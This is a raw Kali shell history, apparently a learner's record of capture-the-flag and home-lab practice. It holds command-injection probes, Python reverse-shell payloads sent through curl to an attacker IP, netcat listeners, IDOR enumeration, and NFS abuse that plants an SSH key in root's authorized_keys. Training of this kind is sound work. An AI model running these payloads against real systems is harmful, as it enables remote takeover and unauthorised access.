+  716  chmod 600 id_rsa
+  717  ssh -i id_rsa root@154.57.164.71 -p 36260
+  718  pwd
+  719  ls
+  720  vim image.php
+  721  apropos LinEnum
+  722  wget https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh
+  723  cat Liq
+  724  cat LinEnum.sh
+  725  history
+  726  sudo python3 SimpleHttpServer 8080
+  727  sudo python3 -m SimpleHttpServer 8080
+  728  sudo python3 -m http.server 8080
+  729  cd htb/intro
+  730  ls
+  731  sudo python3 -m http.server 8080
+  732  jobs
+  733  history
+  734  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn' 
+  735  clear
+  736  curl -i -X POST http://[REDACTED_IP]:31337 \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  737  curl -i -X POST http://[REDACTED_IP]:31337/api/score \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  738  curl -i -X GET http://[REDACTED_IP]:31337/vault \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ"
+  739  cd thm
+  740  ls
+  741  less vault.js
+  742  wget http://[REDACTED_IP]:31337/static/style.css\n
+  743  cat style.css
+  744  curl -i -X GET http://[REDACTED_IP]:31337/vault \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  745  curl -i -X GET http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  746  curl -i -X POST http://[REDACTED_IP]:31337/vault \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  747  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  748  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_cafe"
+  749  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_hotel"
+  750  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_office"
+  751  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_sheriff"
+  752  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_hashley"
+  753  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_yeti"
+  754  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_square"
+  755  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household="
+  756  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=give_me_the_flag"
+  757  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_flag"
+  758  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_inn_flag"
+  759  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_hrabour"
+  760  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_harbour"
+  761  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_harbor"
+  762  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household"
+  763  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household_inn"
+  764  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cypher_stream"
+  765  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cypherstream_inn"
+  766  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cyphercreek_inn"
+  767  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cyphercreek_sheriff"
+  768  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=' or 1=1'"
+  769  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household_name"
+  770  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household_yeti"
+  771  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=yeti_house"
+  772  telnet [REDACTED_IP]
+  773  ftp [REDACTED_IP]
+  774  ls
+  775  cat flag.txt
+  776  mv flag.txt ./htb
+  777  ftp [REDACTED_IP]
+  778  ftp -?
+  779  ftp -a [REDACTED_IP]
+  780  smbclient --help
+  781  smbclient -L //[REDACTED_IP]
+  782  smbclient -L //[REDACTED_IP]/Workshares
+  783  smbclient -N //[REDACTED_IP]/Workshares
+  784  ls
+  785  cat worknotes.txt
+  786  cat flag.txt
+  787  redis
+  788  apropos redis
+  789  ping [REDACTED_IP]
+  790  ls
+  791  mv flag.txt worknotes.txt ./htb
+  792  ls
+  793  cd htb
+  794  ls
+  795  mkdir starting_point
+  796  mv flag.txt worknotes.txt ./starting_point
+  797  ls
+  798  nmap --help
+  799  sudo apt update && sudo apt install redis-cli
+  800  apropos redis
+  801  redis-cli
+  802  redis-cli [REDACTED_IP]
+  803  redis-cli --help
+  804  redis-cli -h [REDACTED_IP]
+  805  apropos lnav
+  806  lnav
+  807  lnav --help
+  808  lnav
+  809  lnav -N
+  810  apropos logwatch
+  811  sleuthkit
+  812  fls
+  813  nmap -sC -sV [REDACTED_IP]
+  814  nmap -sC -sV [REDACTED_IP]
+  815  ping [REDACTED_IP]
+  816  ip addr
+  817  ip -4 a show tun0
+  818  ping [REDACTED_IP]
+  819  nmap -sC -sV [REDACTED_IP]
+  820  ip -4 a show tun0
+  821  ping [REDACTED_IP]
+  822  ping [REDACTED_IP]
+  823  ip -4 a 
+  824  ping google.com
+  825  ifconfig -h
+  826  ifconfig
+  827  ifconfig eth0 down
+  828  sudo ifconfig eth0 down
+  829  ifconfig
+  830  sudo ifconfig eth0 up
+  831  ifconfig
+  832  ping [REDACTED_IP]
+  833  nmap -sC -sV [REDACTED_IP]
+  834  nmap -sC -sV [REDACTED_IP]
+  835  nmap -sC -sV [REDACTED_IP]
+  836  nmap -sC -sV [REDACTED_IP]
+  837  nmap -sC -sV -p 0-65535 [REDACTED_IP]
+  838  sudo openvpn '/home/kali/vm_shared/machines_us-5.ovpn' 
+  839  sudo openvpn '/home/kali/vm_shared/machines_us-1.ovpn'
+  840  sudo openvpn '/home/kali/vm_shared/starting_points_us-starting-point-1-dhcp.ovpn'
+  841  ip addr
+  842  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn'
+  843  nc -lvnp 8888
+  844  sudo usermod -aG vboxsf $USER
+  845  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_inn;id"
+  846  history
+  847  curl -i -X POST http://[REDACTED_IP]:31337 \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  848  curl -i -X POST http://[REDACTED_IP]:31337/api/score \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  849  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_inn;id"
+  850  ping [REDACTED_IP]
+  851  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n  -b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc" \\n  -H "Content-Type: application/x-www-form-urlencoded" \\n  --data-urlencode 'household=creekside_inn;python3 -c '\''import socket,subprocess,os;s=socket.socket();s.connect(("YOUR_VPN_IP",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''
+  852  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n  -b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc" \\n  -H "Content-Type: application/x-www-form-urlencoded" \\n  --data-urlencode 'household=creekside_inn;python3 -c '\''import socket,subprocess,os;s=socket.socket();s.connect(("192.168.162.134",8888));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''
+  853  echo "### Pivot: Testing note capture" >> index.qmd
+  854  echo "Found flag THM{REDACTED} on host [REDACTED_IP]"\n
+  855  cd /home/kali/sf_posts
+  856  ls
+  857  vim ~/.zshrc
+  858  newroom aoc-sq4 base-camp 
+  859  newroom aoc-sq3 "test title"
+  860  ls
+  861  cd ..
+  862  ls
+  863  apropos marktext
+  864  sudo apt search marktext
+  865  nvim
+  866  cat ~/.config/nvim/init.lua
+  867  nvin
+  868  nvim
+  869  touch  ~/.config/nvim/init.lua
+  870  whereis neovin
+  871  whereis neovim
+  872  whereis nvim
+  873  cd ~/.config
+  874  ls
+  875  mkdir nvim
+  876  touch  ~/.config/nvim/init.lua
+  877  nvim  ~/.config/nvim/init.lua
+  878  cd /home/kali/sf_posts
+  879  ls
+  880  nvim notes.md
+  881  ls
+  882  ls current/images
+  883  rm current/images/*
+  884  ls current/images
+  885  nvim ~/.zshrc
+  886  newroom test-room sample-check "Test Room: Pipeline Check"\n
+  887  cleanlog
+  888  nvim ~/.zshrc
+  889  which newroom
+  890  source ~/.zshrc
+  891  which newroom
+  892  rm -rf /home/kali/sf_posts/current\n
+  893  cd ..
+  894  cd ~
+  895  newroom test-room sample-check "Test Room: Pipeline Check"\n
+  896  cd ..
+  897  ls
+  898  rm -rf aoc-sq{3,4}
+  899  ls
+  900  rm -rf 2026-12-07-aoc-sq5-up-the-mountain
+  901  rm -rf aoc-sq2
+  902  newroom aoc-sq2 box-office "AoC Side Quest #2: Box Office"
+  903  ls
+  904  cd ..
+  905  ls
+  906  rm -rf test-room
+  907  ls
+  908  cd ..
+  909  ls
+  910  source ~/.zshrc
+  911  newroom aoc-sq5 up-the-mountain
+  912  echo "### Pivot: Testing note capture" >> index.qmd\n
+  913  echo "Found flag THM{REDACTED} on host [REDACTED_IP]"\n
+  914  nvim ~/.zshrc
+  915  newroom test-room sample-check "Test Room: Pipeline Check"\n
+  916  cleanlog
+  917  cd ..
+  918  ls
+  919  rm -rf 2026-12-07-test-room-sample-check
+  920  cat _metadata.yml
+  921  rm test-capture.png
+  922  rm -rf 2026-12-07-aoc-sq2-box-office
+  923  ls
+  924  nmap -sC -sV -p 0-65535 [REDACTED_IP]
+  925  curl -i -X GET http://[REDACTED_IP]/account.php?user_id={1-55}
+  926  curl -i -X GET http://[REDACTED_IP]/account.php?user_id={1-55} \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  927  curl -i -X GET "http://[REDACTED_IP]/account.php?user_id=[1-55]" \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  928  curl -i -X GET 'http://[REDACTED_IP]/account.php?user_id=[1-55]' \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  929  curl -i -X GET http://[REDACTED_IP]/account.php?user_id=[1-55] \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  930  curl -i -X GET http://[REDACTED_IP]/account.php?user_id='[1-55]' \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  931  curl -i -X GET http://[REDACTED_IP]/account.php?user_id=1 \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv" | grep -i THM
+  932  curl -i -X GET http://[REDACTED_IP]/account.php?user_id=1 \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  933  sudo apt update && sudo apt upgrade -y
+  934  sudo apt install falkon
+  935  falkon --disable-gpu --no-sandbox
+  936  cd vm_shared
+  937  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn'
+  938  ping [REDACTED_IP]
+  939  cd htb
+  940  cd ../htb
+  941  cd ../thn
+  942  cd ../thm
+  943  ls
+  944  nvim race_conditions.py
+  945  python3 race_conditions.py
+  946  cd ~
+  947  cd vm_shared
+  948  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn'
+  949  firefox --safe-mode
+  950  firefox
+  951  firefox --safe-mode
+  952  firefox
+  953  falkon --disable-gpu
+  954  firefox
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004h!!!7!7!7883363 8 !7 !73366
+6[?2004l
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004h!!!7!7!73353 36[?1l>[?2004l
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ curl -i -X POST http://[REDACTED_IP]:31337 \
+-H "Content-Type: application\json" \
+-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"
+}'[?1h=[?2004hcurl -i -X-H "Content-Type: application\json"-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"}'{{/ \a \p \i \/ \s \c \o \r \e \            [REDACTED_IP]:31337/api/score \[?1l>[?2004l
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.12.3
+Date: Mon, 14 Dec 2026 03:45:17 GMT
+Content-Type: application/json
+Content-Length: 69
+Vary: Cookie
+Set-Cookie: session=eyJ3b24iOnRydWV9.ax9mTQ.LPdB6igVgAbd8mFY3rPhil2QCqA; HttpOnly; Path=/
+Connection: close
+
+{"message":"That's... not supposed to happen.","ok":true,"won":true}
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004hhhhistoryhihissttoorryhistory[?1l>[?2004l
+    1  uname -a
+    2  VBoxClient-all
+    3  sudo systemctl enable virtualbox-guest-utils
+    4  sudo systemctl start virtualbox-guest-utils
+    5  sudo reboot 
+    6  shutdown -n
+    7  shutdown -f
+    8  shutdown --now
+    9  shutdown now
+   10  nc -l locallhost -p 8080
+   11  nc -l 127.0.0.1 -p 8080
+   12  nc -l 127.0.0.1:8080
+   13  nc --help
+   14  nc -h
+   15  clear
+   16  nc
+   17  nc -l
+   18  nc -l localhost
+   19  nc -l localhost -p 12345
+   20  nc 127.0.0.1 -p 8080
+   21  nc 127.0.0.1:8080
+   22  nc 127.0.0.1
+   23  nc localhost
+   24  nc localhost -p 12345
+   25  ifconfig
+   26  nc -l localhost -p 12345
+   27  nc -l -p 12345
+   28  nc -h
+   29  nc -u -l 12345
+   30  nc -u -l -p 12345
+   31  nc google.com
+   32  nc google.com 80
+   33  sudo systemctl enable virtualbox-guest-utils
+   34  sudo systemctl start virtualbox-guest-utils
+   35  nmap -sS -sV okademyusa.com -p1-1024
+   36  nmap -sS -sV [REDACTED_IP]-254 -p1-1024
+   37  nmap -sS -sV [REDACTED_IP] -p1-1024
+   38  nmap -sS -sV [REDACTED_IP]-254 -p1-1024
+   39  nslookup 75.75.75.75
+   40  nmap -sS -sV [REDACTED_IP]-254 -p80 -p443
+   41  nmap -sS -sV [REDACTED_IP]-254 -p80,443
+   42  a2enmod proxy_fxgi setenvif
+   43  a2enconf php8.4-fpm
+   44  sudo a2enconf php8.4-fpm
+   45  systemctl reload apache2
+   46  systemctl enable apache2
+   47  systemctl start  apache2
+   48  systemctl reload apache2
+   49  systemctl stop  apache2
+   50  dvwa start
+   51  dvwa-start -h
+   52  find / -name php.ini
+   53  vim /usr/share/dvwa/php.ini
+   54  ls -l  /usr/share/dvwa/php.ini
+   55  man chmod
+   56  chmod a+w  /usr/share/dvwa/php.ini
+   57  sudo chmod a+w  /usr/share/dvwa/php.ini
+   58  ls -l  /usr/share/dvwa/php.ini
+   59  vim /usr/share/dvwa/php.ini
+   60  systemctl reload apache2
+   61  systemctl enable apache2
+   62  systemctl start apache2
+   63  whereis dvwa
+   64  cd /etc/dwva
+   65  cd /etc/dvwa
+   66  ls
+   67  cd config
+   68  ls
+   69  less config.inc.php
+   70  less config.inc.php.dist
+   71  vim  config.inc.php
+   72  sudo vim  config.inc.php
+   73  cd /etc/php
+   74  ls
+   75  cd 8.4
+   76  ls
+   77  cd fpm
+   78  ls
+   79  sudo vim php.ini
+   80  systemctl reload apache2
+   81  dvwa-stop
+   82  dvwa-start
+   83  ls
+   84  sudo vim php.ini
+   85  ls /etc/dvwa/config
+   86  ls /etc/dvwa/config/
+   87  ls -l /etc/dvwa/config/
+   88  sudo apt install dvwa
+   89  sudo apt autoremove
+   90  nc 
+   91  ping -c 4 google.com
+   92  ip addr
+   93  ping -c 4 192.168.56.1
+   94  sudo apt install -y virtualbox-guest-x11
+   95  sudo reboot
+   96  syslog
+   97  ls
+   98  sudo ./VBoxDarwinAdditionsUninstall.tool
+   99  sudo systemctl stop vboxadd-service
+  100  sudo systemctl disable vboxadd-service
+  101  sudo rm -rf /opt/VBoxGuestAdditions-7.0.12
+  102  sudo rm -f /etc/init.d/vboxadd
+  103  sudo rm -f /etc/init.d/vboxadd-service
+  104  sudo apt update
+  105  sudo apt list --upgradable
+  106  sudo apt install -y virtualbox-guest-x11 virtualbox-guest-utils
+  107  sudo systemctll enable virtualbox-guest-utils
+  108  sudo systemctl enable virtualbox-guest-utils
+  109  sudo apt update && sudo apt dist-upgrade -y
+  110  sudo apt install --resinstall -y virtualbox-guest-x11 virtualbox-guest-utils
+  111  apt install --help
+  112  sudo apt --resinstall -y install virtualbox-guest-x11 virtualbox-guest-utils
+  113  sudo apt --reinstall -y install virtualbox-guest-x11 virtualbox-guest-utils
+  114  sudo apt autoremove
+  115  sudo reboot
+  116  cat /var/log/vboxadd-install.log
+  117  sudo cat /var/log/vboxadd-install.log
+  118  sudo dmesg | grep vbox
+  119  lsmod | grep vbox
+  120  systemctl status vboxadd-service
+  121  systemctl status vboxadd-service | less
+  122  sudo cat /var/log/vboxadd-install.log
+  123  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd uninstall
+  124  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd cleanup
+  125  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd status
+  126  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd status-kernel
+  127  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd stop
+  128  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd reload
+  129  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd start
+  130  systemctl status vboxadd-service | less
+  131  systemctl daemon-reload
+  132  systemctl status vboxadd-service | less
+  133  systemctl status vboxadd-service
+  134  systemctl status vboxadd-service | less
+  135  systemctl reload vboxadd-service
+  136  systemctl start vboxadd-service
+  137  systemctl daemon-reload
+  138  journalctl -xeu vboxadd-service
+  139  systemctl status vboxadd-service | less
+  140  sudo rm -f /etc/systemd/system/vboxadd-service.service
+  141  sudo systemctl daemon-reload
+  142  sudo systemctl enable --now virtualbox-guest-utils
+  143  systemctl status vboxadd-guest-utils
+  144  systemctl status vboxadd-service | less
+  145  ls
+  146  ls ./vm_shared/
+  147  ping -c 4 google.com
+  148  ns
+  149  nslookup 75.75.75.75
+  150  wget google.com
+  151  ping -c 4 google.com
+  152  ip addr
+  153  ping -c 4 192.168.56.3
+  154  ping -c 4 192.168.56.1
+  155  nc 192.168.56.3
+  156  nc 192.168.56.3 -p 80
+  157  nc 192.168.56.3 -p 8080
+  158  nc 192.168.56.3 80
+  159  nc --help
+  160  nc -h
+  161  nc 192.168.56.3 8080
+  162  nc -k 192.168.56.3 8080
+  163  nmap -sS -sV 192.168.56.3
+  164  lynx
+  165  lynx -h
+  166  wget http://192.168.56.3
+  167  ls
+  168  cat index.html
+  169  ls
+  170  cat index.html.1
+  171  nmap -sC -sV 192.168.56.3
+  172  nmap -sC -sV 192.168.56.3 > nmap_scan_script_results.txt
+  173  ls
+  174  cp nmap_scan_script_results.txt vm_shared
+  175  login msfadmin@192.168.56.3
+  176  ls
+  177  ip addr
+  178  nmap --help | less
+  179  ping -c 4 192.168.56.3
+  180  nmap -sn 192.168.56.3 -oG week04_ping_sweep
+  181  nmap -sn 192.168.56.0/24 -oG week04_ping_sweep
+  182  nmap -sn -n 192.168.56.0/24 -oG week04_ping_sweep
+  183  ls
+  184  cat week04_ping_sweep
+  185  clear
+  186  nmap -sV -O -n 192.168.56.3
+  187  nmap -sV -O -n 192.168.56.3 -oG week4_ports_services_versions
+  188  ls
+  189  telnet 192.168.56.3
+  190  less week4_ports_services_versions
+  191  less week4_ports_services_versions | grep 80/tcp
+  192  cat week4_ports_services_versions | grep 80/tcp
+  193  cat week4_ports_services_versions | less
+  194  cat week4_ports_services_versions | grep 80/open
+  195  clear
+  196  nmap -A -T4 192.168.56.3 -oG -oN week04_aggresive_scan
+  197  nmap -A -T4 192.168.56.3 -oGN week04_aggresive_scan
+  198  nmap -h | less
+  199  nmap -A -T4 192.168.56.3 -oA week04_aggresive_scan
+  200  nmap -A -T4 -n 192.168.56.3 -oA week04_aggresive_scan
+  201  ip addr
+  202  ftp 192.168.56.3
+  203  ls
+  204  cat week04_aggresive_scan.nmap
+  205  ping google.com
+  206  sudo apt update && sudo apt upgrade nmap -y
+  207  sudo apt autoremove
+  208  apt ?
+  209  apt --help
+  210  apt show nmap
+  211  apt depends nmap
+  212  apt rdepends nmap
+  213  dpkg -s nmap
+  214  dpkg -l
+  215  nmap
+  216  nmap -sn 192.168.56.3
+  217  rlogin -l 192.168.56.4
+  218  rlogin -l msfadmin 192.168.56.4
+  219  rlogin -l root 192.168.56.4
+  220  rlogin -l root 192.168.56.3
+  221  rsh
+  222  rsh-client
+  223  apropos rsh-client
+  224  rsh -l root 192.168.56.4
+  225  rsh -l root 192.168.56.3
+  226  nmap -p0-65535 192.168.56.3
+  227  nmap -p0-65535 -n 192.168.56.3
+  228  nmap -p0-65535 -n -T4 192.168.56.3
+  229  nmap -p0-1024 -n -T4 192.168.56.3
+  230  rlogin -l root 192.168.56.3
+  231  rlogin
+  232  rlogin -l msfadmin@192.168.56.3
+  233  rlogin -l root root@192.168.56.3
+  234  rlogin -l msfadmin msfadmin@192.168.56.3
+  235  rlogin -8 -l root  192.168.56.3
+  236  rsh -l root 192.168.56.3 /bin/bash
+  237  ssh msfadmin@192.168.56.3
+  238  ls
+  239  cat week04_ping_sweep | less
+  240  cat week4_ports_services_versions| less
+  241  sudo apt update && sudo apt install netkit-rsh-client
+  242  telnet 192.168.56.3
+  243  telnet -h
+  244  telnet --usage
+  245  telnet -l root 192.168.56.3
+  246  telnet 192.168.56.3
+  247  ping 192.168.5565.3
+  248  ping 192.168.56.3
+  249  rlogin -l root 192.168.56.3
+  250  msfconsole
+  251  ls ~/.msf4
+  252  ls ~/.msf4/modules
+  253  ls /usr/share/metasploit-framework/modules/
+  254  cat /usr/share/metasploit-framework/modules/README.md
+  255  ping 192.168.56.3
+  256  nmap -p0-65535 -n -T4 192.168.56.3
+  257  nmap -p0-1024 -n -T4 192.168.56.3
+  258  ip addr
+  259  nmap -p0-65535 -n -T4 192.168.56.3
+  260  rlogin -l root 192.168.56.3
+  261  rpcinfo -p 192.168.56.3
+  262  showmount -e 192.168.56.3
+  263  showmount -h
+  264  showmount --all 192.168.56.3
+  265  man showmount
+  266  ssh-keygen 
+  267  ssh-keygen --rsa
+  268  ssh-keygen -t rsa
+  269  mkdir /tmp/r00t
+  270  man mount
+  271  mount -t nfs 192.168.56.3:/ /tmp/r00t/
+  272  cat ~/.ssh/id_rsa >> /tmp/r00t/root/.ssh/authorized_keys
+  273  man mount
+  274  sudo mount -t nfs 192.168.56.3:/ /tmp/r00t/
+  275  mount
+  276  mount | grep 192.168.56.3
+  277  cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  278  sudo cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  279  ls /tmp/r00t/root
+  280  ls -l/tmp/r00t/root
+  281  ls -l /tmp/r00t/root
+  282  ls -l /tmp/r00t/
+  283  sudo chmod a+w /tmp/r00t/root
+  284  ls -l /tmp/r00t/
